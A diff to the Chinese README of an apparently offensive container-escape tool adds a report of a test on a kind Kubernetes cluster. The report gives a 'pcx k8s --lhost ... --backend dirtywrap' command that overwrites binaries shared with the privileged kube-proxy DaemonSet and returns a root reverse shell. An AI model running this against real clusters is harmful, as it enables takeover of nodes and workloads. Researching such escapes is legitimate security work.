@@ -70,6 +70,8 @@ quit                 退出（退出前自动还原 read() 代码）
 - 前提：攻击容器的镜像需要和被攻击的特权 DaemonSet 共用含这些二进制的镜像层（例如都 `FROM` 同一个基础镜像）；目标是 ELF64 x86-64；kube-proxy 只有 ipvs 模式才调用 ipset，iptables 模式调用 xtables/nft，建议按集群实际调用传入 `--target`。
 - 这里做的是入口点替换 + 反弹 shell；原项目那种挂载宿主盘写 marker 的静态 ELF payload 可以替换 `revshell.S` 或自行扩展。
 
+**真实集群验证（kind）**：kind v0.33.0 + kindest/node:v1.31.0（Kubernetes v1.31.0，containerd 1.7.18，节点 Debian 12）。攻击 pod 的镜像直接 `FROM registry.k8s.io/kube-proxy:v1.31.0` 并加入 pcx/busybox，以 uid 1000 运行；`kube-system` 里的 `kube-proxy` DaemonSet（`privileged: true`、`hostNetwork: true`、同一 kube-proxy 镜像）是真实特权工作负载。在攻击 pod 里执行 `pcx k8s --lhost <pod IP> --lport 4641 --backend dirtywrap`（4 个默认目标入口点各写入 247 字节），再创建一个 Service 触发 kube-proxy 同步，kube-proxy 容器执行被改写的 xtables 二进制后以 `uid=0 CapEff=0x1ffffffffff` 回连，管理端显示 `[PRIVILEGED]`；`quit` 后 4 个目标全部恢复，kube-proxy 保持 Running。
+
 ## 文件
 
 | 文件 | 说明 |
